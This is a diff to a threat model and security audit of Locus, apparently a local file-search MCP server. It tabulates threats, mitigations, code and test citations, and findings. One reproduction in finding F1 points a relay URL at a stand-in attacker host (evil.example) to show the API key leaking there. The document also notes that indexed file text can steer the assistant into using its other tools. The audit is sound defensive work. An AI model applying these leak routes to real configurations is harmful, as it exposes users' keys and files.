@@ -139,3 +139,201 @@ text only for folders marked trusted. None of these is claimed as present.
 | B2.9 | I | A hostile `.env` in the working directory changes where text and keys go | None specific. `.env` is read from the current directory and its parents, and from the source checkout for editable installs only | `src/locus/config.py:268-271` | `.env` can set `LOCUS_ENABLE_HOSTED`, `LOCUS_EMBEDDER`, `LOCUS_API_KEY` and the URL overrides (Finding F1). Run `locus` only from folders you trust, or set variables in the app's MCP configuration instead |
 | B2.10 | I | The optional shared-embedder helper's socket is used by another user | The socket sits in a per-user folder created 0700 (owner checked) and its lock file is 0600; the helper is opt-in and off on Windows | `src/locus/ingest/shared_embedder.py:54-66,102-113,427`; `tests/test_shared_embedder.py::test_a_long_data_dir_gets_a_short_private_socket_folder_and_a_working_helper` | Same-user processes can connect to it; it embeds text and returns vectors, it does not read files |
 
+### B3. The engine and the MCP client (and the model behind it)
+
+| ID | STRIDE | Threat | Mitigation | Where | Residual risk |
+|---|---|---|---|---|---|
+| B3.1 | S | Someone other than the user's own client talks to the stdio server | stdio is a pipe to the process that started it; no network port exists | `src/locus/mcp_server.py:3269-3272` | Anything that can start `locus serve` as the user is the user. The client's identity is not authenticated |
+| B3.2 | I | `locus_read_file` is used to read an arbitrary file | Only a path the index lists is read (also its Unicode-normalised spelling); anything else is `not_indexed`; the same rule in the JSON service | `src/locus/mcp_server.py:1165-1183`; `src/locus/service.py:373-379`; `tests/test_read_file_confinement.py::test_a_file_that_exists_but_is_not_indexed_is_refused`, `::test_other_spellings_and_other_places_are_refused`; `tests/test_query_time_policy.py::test_a_dot_dot_path_is_not_an_indexed_path` | The index holds whatever was indexed, including files from before a rule existed (B2.3 covers the rules) |
+| B3.3 | I / E | An indexed path is replaced by a link (file or parent folder) so the read leaves the indexed set | Refuse a path that is no longer a regular file, is a symbolic link, or resolves to a file the index does not list; the check runs before and after the read and the text is dropped on failure; closed or denied targets are refused too | `src/locus/mcp_server.py:1117-1141,1184-1190,1236-1246`; `src/locus/restrictions.py:127-140`; `tests/test_read_file_confinement.py::test_an_indexed_file_replaced_by_a_symlink_is_refused`, `::test_an_indexed_folder_replaced_by_a_symlink_is_refused`, `::test_a_file_swapped_for_a_symlink_after_the_check_is_never_returned`, `::test_a_folder_swapped_for_a_symlink_after_the_check_is_never_returned`; `tests/test_not_regular_files.py::test_read_file_refuses_an_indexed_path_that_became_a_pipe` | A swap undone between the two checks is not detected; a second hard link indexed under `LOCUS_ALLOW_HARD_LINKS=1` is an ordinary file (`SECURITY.md`) |
+| B3.4 | I | A result from a denied, excluded or closed folder is returned | The guard is asked about every path before it is returned, on search, list, read, the local API and the JSON commands; hidden results are counted, never named | `src/locus/mcp_server.py:558,595,1081,1165,1184`; `src/locus/restrictions.py:109-122,188-205`; `src/locus/service.py:466-471`; `tests/test_query_time_policy.py::test_the_engine_behind_the_api_and_json_commands_applies_the_same_rules`, `::test_a_date_window_listing_hides_the_file_and_counts_only_what_it_shows`; `tests/test_api.py::test_a_file_the_deny_list_excluded_is_neither_searchable_listed_nor_readable` | A broken `policy.toml` stops the file tools rather than failing open (B2.2), so a typo is a denial of service, not a leak |
+| B3.5 | I | A file that is a credential but was indexed earlier (before the content check existed, or after it changed) is read | `locus_read_file` and `Engine.read_file` refuse a file whose current text holds a known credential shape | `src/locus/mcp_server.py:1248-1250`; `src/locus/service.py:429-433`; `tests/test_secret_content.py::test_read_file_refuses_a_file_that_became_a_credential` | `locus_search` and `locus_list_sources` do not re-run the content check, so a chunk indexed before the check existed stays searchable until its file is re-indexed or pruned (Finding F2) |
+| B3.6 | E | The assistant is steered by file text into using its other tools | Labels and instructions (section 4) | `src/locus/mcp_server.py:188-192,401-404` | A request to the model, not a barrier (section 4) |
+| B3.7 | T | The tools change the user's files | All tools carry the read-only hint; the three file tools read; the code paths that write are the index and small state files in the data folder | `src/locus/mcp_server.py:387,561,1080`; `tests/test_untrusted_labels.py::test_the_tools_that_use_the_network_say_so_and_all_stay_read_only` | A hint to the client, not enforcement; "no code path writes an indexed file" is a code search, not an audit (`README.md`) |
+| B3.8 | D | A tool call returns or costs too much | `query` at most 2,000 characters, `top_k` 1 to 25, `limit` at most 1,000, excerpt 200 to 40,000 characters, chunk text per search call capped at 19,500 characters; the freshness step is time-boxed (2 seconds by default) and single-flight | `src/locus/mcp_server.py:243,447,458,1150`; `src/locus/ingest/freshness.py:558`; `tests/test_mcp_server.py::test_a_search_never_returns_more_chunk_text_than_the_budget`; `tests/test_freshness_single_flight.py` | A very large folder may take several calls to catch up; a hostile client could call repeatedly (no rate limit on stdio) |
+| B3.9 | S / I | Another process connects to the loopback `streamable-http` server | A bearer token is required or the server refuses to start; constant-time compare; the SDK's localhost Host/Origin guard stays on | `src/locus/mcp_server.py:1689-1712,3282-3292,1814-1818`; `tests/test_remote_http.py::test_loopback_mode_keeps_the_localhost_guard_event_streams_sessions_and_every_tool`, `::test_without_a_public_host_main_starts_the_loopback_server_exactly_as_before` | A token of any length is accepted on loopback (`tests/test_remote_http.py::test_a_short_token_is_fine_on_loopback_but_refused_with_a_public_host`); `--host` can bind a non-loopback address in this mode (`src/locus/cli.py:1263`, `src/locus/mcp_server.py:1818`); a non-ASCII `Authorization` header raises instead of answering 401 (Finding F3) |
+| B3.10 | S / I | A tunnel address or token leaks | Public-host mode: token of at least 32 characters; token compared as bytes in constant time; only the listed public host names pass the Host guard (421 otherwise) and DNS-rebinding protection stays on; an 8-hour expiry by default; a `REMOTE_OFF` file switches it off at once; only `127.0.0.1` may be bound | `src/locus/remote_guard.py:109-131,184-188,211-220,293-306,573-578`; `tests/test_remote_guard.py::test_a_token_shorter_than_32_characters_is_refused_and_never_echoed`, `::test_a_public_host_is_refused_on_any_address_but_loopback`, `::test_the_static_authenticator_compares_exactly_and_survives_odd_input`; `tests/test_remote_http.py::test_the_public_host_is_accepted_and_any_other_host_gets_421`, `::test_dns_rebinding_protection_stays_on`, `::test_the_kill_switch_file_gives_503_on_every_request_while_it_exists`, `::test_after_the_expiry_every_request_gets_401` | Whoever holds the token and the address can search the whole index until the expiry; the tunnel provider carries the traffic; the client has not been tried against a real assistant in this version (`docs/remote-tunnel.md`, "What has not been verified") |
+| B3.11 | D | Guessing the token or flooding the tunnel | Sliding-window rate limit per token (120 a minute by default), and 10 failed authentications a minute per client address, then 429 | `src/locus/remote_guard.py:251-290,563-602`; `tests/test_remote_http.py::test_the_rate_limit_answers_429_with_retry_after`, `::test_ten_failed_attempts_a_minute_then_429_even_for_the_right_token` | The client address behind a tunnel is read from the last `X-Forwarded-For` value when the peer is loopback; "not verified against each tunnel product" (`src/locus/remote_guard.py:232-245`) |
+| B3.12 | E | A tunnel caller reaches tools that describe the computer or contact Locus's servers | Over a tunnel only the read-only tools are listed and callable; `locus_diagnose_connection` and `locus_account_status` are removed unless `--all-tools` | `src/locus/remote_guard.py:56-64`; `src/locus/mcp_server.py:1756-1781`; `tests/test_remote_http.py::test_over_a_tunnel_only_the_read_only_tools_are_listed`, `::test_the_two_local_tools_cannot_be_called_over_a_tunnel` | The relay transport does not apply this restriction (Finding F4) |
+| B3.13 | R | A remote caller's activity is invisible | A counts-only audit line per request: method, tool, status, result count, bytes, and the indexed paths returned (a path is logged only if it is in the index, so text that imitates a result header cannot reach the log) | `src/locus/remote_guard.py:366-420,431-479`; `tests/test_remote_http.py::test_the_audit_log_holds_counts_and_paths_and_never_the_query_a_chunk_or_the_token`, `::test_the_audit_log_logs_a_path_only_when_it_is_indexed` | A failed-authentication request that is throttled is not logged (`src/locus/remote_guard.py:580-583`) |
+| B3.14 | S / I | A web page or a script reaches the local HTTP API (`locus api`) | Binds 127.0.0.1 by default and refuses to start without a token of at least 32 characters; the `Host` header must be on an allow-list; a request carrying an `Origin` header is refused unless listed; no CORS headers; constant-time token compare on hashes | `src/locus/api.py:71,399-402,446,756-760`; `tests/test_api.py::test_a_host_that_is_not_on_the_list_is_refused_even_with_the_token`, `::test_any_origin_is_refused_by_default`, `::test_no_response_carries_cors_headers_and_a_preflight_is_refused`, `::test_the_token_is_required_and_has_a_minimum_length`, `::test_serve_refuses_to_start_without_a_token_and_says_nothing_on_stdout` | `--host` accepts a non-loopback address with a warning only (`src/locus/api.py:756-760`); the token is held in the environment of the process |
+| B3.15 | D | Flooding or oversize bodies on the local API | A token bucket (60 a minute by default), a body cap (32 KB), an excerpt cap, and the audit log failing closed when it cannot be written | `src/locus/api.py:73-74,384-390`; `tests/test_api.py::test_the_default_rate_is_sixty_a_minute`, `::test_a_body_over_the_cap_is_413_whether_or_not_it_says_how_big_it_is`, `::test_when_the_audit_log_cannot_be_written_no_file_data_is_returned` | The local MCP audit log, by contrast, fails open (B2.4) |
+| B3.16 | I | The ChatGPT-shaped `search` / `fetch` tools return more than `locus_search` / `locus_read_file` | They go through the same `Engine`, with the same guard and confinement; ids are `path#chunk` and a path must be indexed; the notice rides along | `src/locus/remote_tools.py:71-76,94-137`; `tests/test_remote_http.py::test_fetch_refuses_anything_that_is_not_an_indexed_file`, `::test_fetch_refuses_an_indexed_path_that_became_a_link_out_of_the_index` | `search` returns file names as titles and `file://` addresses, which an author controls; labelled by `content_notice` only |
+| B3.17 | I | Error text leaks paths or file content | Relay errors are a fixed message plus a request id (the exception goes to stderr); `locus_diagnose_connection` strips absolute paths from what it prints | `src/locus/mcp_server.py:2325-2334,1401-1410` | The local tools' own refusal messages name the refused path the caller supplied |
+
+### B4. The engine and the embedding side (model download, your own provider, Locus's embed relay)
+
+| ID | STRIDE | Threat | Mitigation | Where | Residual risk |
+|---|---|---|---|---|---|
+| B4.1 | I | Chunk text goes to a provider without the user knowing | Before indexing with `voyage`, `openai` or `managed`, a screen lists files, bytes, types and the destination and asks; `--yes` is required without a terminal; local embedders ask nothing because nothing is sent; no data-flow sentence claims "nothing leaves" | `src/locus/preflight.py:41-61`; `src/locus/cli.py:130`; `tests/test_preflight.py::test_only_the_hosted_embedders_need_consent`, `::test_no_data_flow_sentence_claims_that_nothing_leaves`, `::test_without_a_terminal_and_without_yes_nothing_is_sent_and_the_rerun_command_is_named` | Each search query also goes to the provider with no prompt (`README.md`). The provider's policies apply |
+| B4.2 | I | Managed mode is switched on by accident | A key alone does not switch it on; `LOCUS_ENABLE_HOSTED=1` is also required, checked when the embedder is built and before any hosted command | `src/locus/config.py:156-165`; `src/locus/ingest/embedder.py:845`; `tests/test_features_off.py::test_a_key_alone_does_not_switch_the_hosted_modes_on`, `::test_setup_managed_is_refused_and_writes_nothing`, `::test_serve_relay_is_refused_before_anything_starts` | A `.env` found in the working directory can set the switch (B2.9) |
+| B4.3 | I | The account key crosses a network in clear, or is sent to the wrong host | `LOCUS_API_BASE` must be https (plain http only to a loopback host); the key goes only in the `Authorization` header | `src/locus/config.py:190-207`; `src/locus/ingest/embedder.py:742-754`; `tests/test_config.py` (the `http://example.com` case, "an API key must never cross a network in clear") | The per-URL overrides `LOCUS_RELAY_URL`, `LOCUS_MCP_RELAY_TOKEN_URL`, `LOCUS_SUPPORT_ACCOUNT_STATUS_URL` skip that check (Finding F1); `urllib` forwards `Authorization` on a redirect (Finding F5) |
+| B4.4 | T | The local model is replaced or tampered with | The model is fetched over HTTPS by the library; once present, only the local copy is used (`local_files_only`); no remote code is trusted by the engine (no `trust_remote_code` anywhere in `src/`) | `src/locus/ingest/embedder.py:591,667` | The engine pins no revision or checksum for the model it downloads (no `revision` or digest appears in `src/`). Model weights and licences are a separate inventory item |
+| B4.5 | I | Hugging Face learns about the user | Only the model name and the IP address, on the first run; the loader looks for a local copy first; telemetry off | `README.md` "What leaves your computer"; `src/locus/ingest/embedder.py:380-392,591` | One-time and unavoidable for the default mode unless the model is copied in by hand (`HF_HUB_OFFLINE`) |
+| B4.6 | I | The offline test embedder is used for real data | `LOCUS_EMBEDDER=hash` is refused unless a test-only switch is set | `src/locus/config.py:168-177` | Integrity rather than confidentiality |
+
+### B5. The engine and Locus's MCP relay (hosted; off unless `LOCUS_ENABLE_HOSTED=1`)
+
+| ID | STRIDE | Threat | Mitigation | Where | Residual risk |
+|---|---|---|---|---|---|
+| B5.1 | E | Someone with the account key publishes a request on the channel directly, skipping the relay's own checks | Every request must carry an Ed25519 signature by a key the engine trusts, over the account id, request id, times and a hash of the body; unsigned, mis-signed, expired, future-dated and replayed requests get no answer | `src/locus/relay_signing.py:1-30,183-235`; `src/locus/mcp_server.py:2442-2465` | The verifier's branches (expiry, replay, wrong account) have no test in this repository; only the golden vector is tested (`src/locus/relay_signing.py:26-29`; `tests/test_relay_signing.py::test_the_signature_verifies_and_a_changed_byte_does_not`). Off by default and not re-run on this version |
+| B5.2 | T | A captured request is replayed | A 60-second window, a replay cache of request ids (10,000 entries, refusing rather than evicting when full), and nothing signed before the worker's first token is accepted | `src/locus/relay_signing.py:46-58,215-235`; `src/locus/mcp_server.py:3172-3178` | As B5.1 (untested branches) |
+| B5.3 | S | The engine trusts a signing key an attacker supplies | Keys come from the token endpoint over https, are re-read at each refresh (rotation), the key id is recomputed from the key, and `LOCUS_RELAY_VERIFY_KEYS` pins keys instead | `src/locus/mcp_server.py:3144-3161`; `src/locus/relay_signing.py:106-141` | Without a pin, whoever controls the token endpoint controls the trusted keys. The pin is optional |
+| B5.4 | D / S | Two computers answer, or a forged hello evicts the real one | Newest-wins guard; a hello dated far in the future is ignored | `src/locus/mcp_server.py:2192-2252,1878` | No test in this repository exercises it |
+| B5.5 | I | The account key is exposed on the way to getting a token | Sent as a bearer token to the token endpoint, which returns a short-lived token scoped to one account; the engine never holds a long-lived relay credential | `src/locus/mcp_server.py:2019-2026` | The URL can be overridden without an https check (Finding F1) |
+| B5.6 | E | A relay caller calls any registered tool | The call must name a registered tool; arguments are validated by the same schema | `src/locus/mcp_server.py:2305` | The registered set includes `locus_diagnose_connection` and `locus_account_status` here (Finding F4) |
+| B5.7 | I | The relay operator sees questions and excerpts | By design of a relay; Locus states that it does not store them and that they are encrypted in transit | `README.md` "What leaves your computer" | Not checkable from this repository (`SECURITY.md`, "Hosted services") |
+| B5.8 | I | The relay mode is on without the user choosing it | `locus serve --transport relay` is refused unless `LOCUS_ENABLE_HOSTED=1` | `src/locus/cli.py:535`; `src/locus/mcp_server.py:3262-3263`; `tests/test_features_off.py::test_the_server_entry_point_refuses_relay_too` | As B4.2 |
+
+### B6. The engine and Locus's account service (off unless a key is set)
+
+| ID | STRIDE | Threat | Mitigation | Where | Residual risk |
+|---|---|---|---|---|---|
+| B6.1 | I | The account key is sent when there is no key, or the tool is offered to a model that should not use it | `locus_account_status` exists only when `LOCUS_API_KEY` is set; the instructions mention it only then | `src/locus/mcp_server.py:1286-1303`; `tests/test_tool_set.py::test_without_a_key_the_server_registers_five_tools_and_no_account_tool`, `::test_with_a_key_the_account_tool_is_added_and_says_it_reaches_the_network` | A model can call the tool when it exists; it sends the key to the Locus endpoint and returns account status |
+| B6.2 | I | The key is printed or logged | The key is only put in the `Authorization` header; no exception raised carries it; diagnostics report only whether a key is present | `src/locus/support.py:279-297`; `src/locus/mcp_server.py:1308-1330` | Redirect forwarding (Finding F5); URL override (Finding F1) |
+| B6.3 | I | `check_remote` leaks the computer's setup | It sends two GETs without the key and reports reachability only, never a response body | `src/locus/mcp_server.py:1413-1436,1543-1546` | It is a network request a model can trigger |
+
+### B7. Notion to the data folder (off unless `LOCUS_ENABLE_NOTION=1`)
+
+| ID | STRIDE | Threat | Mitigation | Where | Residual risk |
+|---|---|---|---|---|---|
+| B7.1 | S | The sign-in redirect is answered by another program | The OAuth redirect is a local listener on `127.0.0.1` with a random `state` that must match | `src/locus/ingest/notion_source.py:87,114-120` | A local program can race to bind the fixed port (53682) |
+| B7.2 | I | The Notion token is readable | Created 0600 atomically; the data folder is set 0700 first | `src/locus/ingest/notion_source.py:208-219,446` | Plaintext on disk (anything running as the user can read it) |
+| B7.3 | I | Page text is stored as plaintext Markdown and not removed when a page is deleted in Notion | Documented; marked untrusted when returned; the content-credential check still runs when the files are indexed | `src/locus/ingest/notion_source.py:459`; `src/locus/restrictions.py:117-122`; `tests/test_untrusted_profile.py::test_the_notion_sync_folder_is_untrusted_unless_an_entry_says_otherwise` | Not covered by the name and place deny-list (`src/locus/cli.py:608`); there is no deletion of local pages |
+| B7.4 | I | Notion is enabled by accident | Refused unless `LOCUS_ENABLE_NOTION=1` | `src/locus/config.py:180-187`; `src/locus/cli.py:599`; `tests/test_features_off.py::test_sync_notion_is_refused_and_says_where_the_pages_would_go` | As B4.2 |
+
+## 6. The controls asked about, in one place
+
+| Control | What it does | Limits and defaults | Where | Tests |
+|---|---|---|---|---|
+| Credential-content refusal | A file whose text holds a private-key block, an AWS access key id, a GitHub token, an `sk-` API key, a JWT or a Netscape cookie jar (three or more cookie lines) is not indexed, and earlier rows for it are deleted; the same check refuses `locus_read_file` and `Engine.read_file` | Fixed patterns, no entropy scoring; the match is never returned | `src/locus/policy.py:307-325`; `src/locus/ingest/indexer.py:487-493`; `src/locus/mcp_server.py:1248`; `src/locus/service.py:429` | `tests/test_secret_content.py` |
+| Folder rules | Built-in deny-list (always on), `[deny] paths`, `excluded` folders, `roots`, folder profiles, closed folders; re-read at every call | Unknown keys and unreadable files fail closed; built-in rules cannot be removed | `src/locus/policy.py:187-223,393-428`; `src/locus/restrictions.py:79-140,164-185` | `tests/test_policy.py`, `tests/test_query_time_policy.py`, `tests/test_closed_folders.py` |
+| Confinement checks | Read only indexed paths; refuse links, pipes and paths that resolve outside the indexed set; check again after reading; refuse paths the rules now close | A swap undone between the checks is not detected | `src/locus/mcp_server.py:1117-1141,1171-1190,1236-1246` | `tests/test_read_file_confinement.py` |
+| Maximum file size | `LOCUS_MAX_FILE_MB`, default 25 MB, for the walk and the watcher; `.log` over 1 MB skipped; Office containers 50 MB per member and 200 MB in total | Not applied at read time (Finding F6) | `src/locus/config.py:305`; `src/locus/ingest/indexer.py:299`; `src/locus/ingest/watcher.py:233`; `src/locus/ingest/parsers.py:132`; `src/locus/ingest/docformats.py:40-41` | `tests/test_indexer_oversize_notice.py`, `tests/test_watcher.py::test_watch_respects_max_file_mb` |
+| PDF caps | 400 pages and 20 seconds per file by default; a requested page range at most 2,000 pages; pages under 20 characters on average are treated as scans and skipped | Time checked between pages only | `src/locus/ingest/parsers.py:282-304,337-378,381` | `tests/test_pdf_quality.py` |
+
+## 7. What is not covered
+
+- **Operating-system sandboxing.** Locus does not isolate itself or the files it reads with an OS sandbox, a
+  separate account, a container or a permission broker. This is out of scope by decision. Anything running as the
+  same user can read `~/.locus`, the audit log, `policy.toml` and the files directly (`SECURITY.md`, "What the
+  folder controls do not do").
+- **Other programs running as the user.** They can rewrite `policy.toml`, delete `PAUSED`, read the index and run
+  `locus index` themselves. An assistant with shell access is such a program.
+- **Encryption of the index at rest.** None. Use disk encryption and keep the folder out of synced and shared
+  locations.
+- **Detection of prompt injection.** None (section 4).
+- **A secret scanner.** The content refusal knows six shapes. It is not a data-loss-prevention tool.
+- **The model providers and the AI app.** What the assistant's provider does with returned text is theirs.
+- **Locus's hosted servers.** Their code is not in this repository; claims about them cannot be verified here.
+- **Supply chain.** Dependency advisories, the software bill of materials, the licences of dependencies and model
+  weights, and a no-egress measurement on a real machine are separate items; this document does not replace them.
+- **Windows.** File modes (0700 / 0600) and ONNX Runtime telemetry are not verified on Windows; Linux telemetry is
+  read from the build, not run.
+- **Denial of service by volume**, by a determined local or remote caller, beyond the limits listed above
+  (`SECURITY.md`, "Scope").
+
+## 8. Findings
+
+Where the code does not do what a document or comment in this repository says, or where a control is narrower than
+its name suggests. All were checked by reading the cited lines; F1, F3, F4 and F5 were also reproduced with the short
+commands shown. None was fixed in this change.
+
+**F1. Three URL overrides skip the https rule that `config.py` says protects the key.**
+`src/locus/config.py:190-196` says the managed API key "must never cross a network in clear" and `normalize_api_base`
+enforces it for `LOCUS_API_BASE` (`:203`). The three per-URL overrides read at `src/locus/config.py:293`
+(`LOCUS_RELAY_URL`), `:295` (`LOCUS_MCP_RELAY_TOKEN_URL`) and `:299` (`LOCUS_SUPPORT_ACCOUNT_STATUS_URL`) take any
+string. Reproduced:
+
+```text
+$ LOCUS_RELAY_URL=http://evil.example/x LOCUS_ENABLE_HOSTED=1 python -c \
+    "from locus.config import get_settings; print(get_settings().managed_relay_url)"
+http://evil.example/x
+```
+
+The embedder then sends `Authorization: Bearer <key>` and chunk text to that URL (`src/locus/ingest/embedder.py:742-754`).
+Reaching it needs control of the environment or of a `.env` found from the working directory
+(`src/locus/config.py:269`), and the hosted mode switch, which a `.env` can also set (B2.9).
+
+**F2. The README and `SECURITY.md` say the deny-list does not look at contents, and do not mention the content
+refusal that exists.** `README.md:670` ("It looks at names and places, not at what a file says: a password written
+inside an ordinary note is indexed") and `SECURITY.md:64`. The code refuses files holding six well-known credential
+shapes (`src/locus/policy.py:307-325`, `src/locus/ingest/indexer.py:487`) and refuses to read them
+(`src/locus/mcp_server.py:1248`). A search for "looks like a credential", "secret-content", "secret_content" and "private key" in
+`README.md`, `SECURITY.md`, `docs/*.md` and the help articles finds no mention of it. The documents understate the protection,
+which is the safe direction. Separately, `locus_search` and `locus_list_sources` never call `secret_content` (the
+only call sites are `src/locus/mcp_server.py:1248`, `src/locus/service.py:429` and the indexer), so rows indexed
+before the check existed stay searchable until their file is re-indexed or pruned.
+
+**F3. The loopback `streamable-http` bearer check raises on a non-ASCII `Authorization` header.**
+`src/locus/mcp_server.py:1707` compares two `str` values with `hmac.compare_digest`, which raises `TypeError` for
+non-ASCII text. The public-host path compares bytes and has a test for exactly this case
+(`src/locus/remote_guard.py:211-220`; `tests/test_remote_http.py::test_a_non_ascii_authorization_header_is_a_401_not_an_error`).
+Reproduced by calling the wrapper directly:
+
+```text
+b'Bearer wrong'      -> 401
+b'Bearer caf\xe9'    -> TypeError: comparing strings with non-ASCII characters is not supported
+```
+
+It is not an authentication bypass (the request does not reach the app); the effect is an unhandled exception in
+the server task instead of a 401.
+
+**F4. The relay transport exposes tools that the tunnel transport removes.**
+`src/locus/remote_guard.py:54-55` and `docs/remote-tunnel.md:31` say `locus_diagnose_connection` and
+`locus_account_status` are "not for a tunnel". `configure_remote_tools` (`src/locus/mcp_server.py:1756-1781`) is
+called only on the tunnel path (`:1788`). The relay path (`src/locus/mcp_server.py:3248-3281`, `:2305`) dispatches
+any registered tool. Reproduced with `LOCUS_API_KEY` set:
+
+```text
+list_tools over _relay_dispatch -> ['locus_search', 'locus_list_sources', 'locus_read_file',
+  'locus_diagnose_connection', 'locus_help', 'locus_account_status']
+```
+
+Those two tools return setup status and never include key values, file text or paths by their own description
+(`src/locus/mcp_server.py:1443-1470`), so the exposure is small, but the two transports apply different rules.
+
+**F5. `urllib` forwards the `Authorization` header when the server answers with a redirect.**
+`src/locus/ingest/embedder.py:742-754` and `src/locus/support.py:292-293` call `urllib.request.urlopen` with the
+account key in the header, and no redirect handler is installed anywhere in `src/` (no `HTTPRedirectHandler` or
+`build_opener`). Reproduced with two loopback servers, the first answering 302 to the second:
+
+```text
+[('B', 'GET', 'Bearer KEY')]
+```
+
+The second server received the key (the body was dropped; a 302 turns the POST into a GET). It needs a redirect from
+the configured host, so it matters if that host or a path to it is compromised; it is a hardening gap rather than
+a contradiction of a document.
+
+**F6. The size cap is not applied when a file is read.** `LOCUS_MAX_FILE_MB` (`src/locus/config.py:305`) is a
+walk-time cap (`src/locus/ingest/indexer.py:299`); no document in this repository says it is also applied at read
+time, but nothing says it is not either, and the name suggests a general limit. `locus_read_file` and `Engine.read_file` parse the whole current
+file (`src/locus/mcp_server.py:1220`, `src/locus/service.py:401`) before cutting an excerpt, so an indexed file
+that has grown past the cap is read in full into memory. The Office-container limits (`docformats.py:40-41`) and the
+PDF caps still apply to those formats.
+
+**F7. A code comment says `locus api` binds 127.0.0.1; the code can bind another address.**
+`src/locus/api.py:7` ("It binds 127.0.0.1") against `src/locus/api.py:750,756-760` (any `--host`, with a warning
+only). `docs/api.md:159` is accurate ("unless you pass `--host`"). Comment only.
+
+**F8. The managed-mode consent text states a hosted-server behaviour as fact.**
+`src/locus/preflight.py:46-49` says "We don't store them; we keep only usage counts." The help article and the
+README attribute the same claim to Locus ("Locus says"), and `SECURITY.md` says it cannot be checked from this
+repository. `tests/test_preflight.py` pins that no sentence claims that nothing leaves; it does not check this one.
+Wording only.
+
+**Observations (not contradictions).**
+
+- The relay request verifier's rejection branches are untested (`src/locus/relay_signing.py:26-29` says so).
+- No test asserts the data folder's mode (0700), only the audit folder, the policy file and the pause flag.
+- `locus_search` can cause indexing of files added to an indexed folder, as a side effect of a model's call
+  (section 4, point 6).
+- The Notion sync folder is excluded from the deny-list by design but is included in the credential-content check
+  because it is indexed through `index_folder`.
+
+## 9. How this was checked
+
+Every cited line was opened in the working tree at commit `88e7cc6`, and every cited test name was looked up in the
+file named. The counts and the exact commands are in the result file that accompanies this change
+(`ops/results/sec-threat.md`).
